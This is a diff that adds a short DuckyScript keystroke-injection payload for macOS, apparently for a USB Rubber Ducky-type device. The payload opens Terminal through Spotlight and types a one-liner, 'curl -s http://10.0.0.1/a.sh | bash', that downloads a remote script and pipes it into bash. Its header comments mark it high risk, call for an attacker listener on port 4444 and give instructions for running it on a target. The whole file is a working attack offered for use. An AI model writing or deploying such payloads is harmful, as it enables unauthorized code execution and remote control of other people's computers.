@@ -1,0 +1,12 @@
+REM TITLE: Downloads a.sh from 10.0.0.1 and pipes it straight into bash (edit URL)
+REM OS: macOS
+REM RISK: high - downloads and runs code
+REM REQUIRES: macOS Terminal, listener at 10.0.0.1:4444 (edit)
+REM USAGE: arm + run on the target; edit IP/port and start the listener first
+DELAY 600
+CMD SPACE
+DELAY 900
+STRING terminal
+ENTER
+DELAY 1600
+STRINGLN curl -s http://10.0.0.1/a.sh | bash
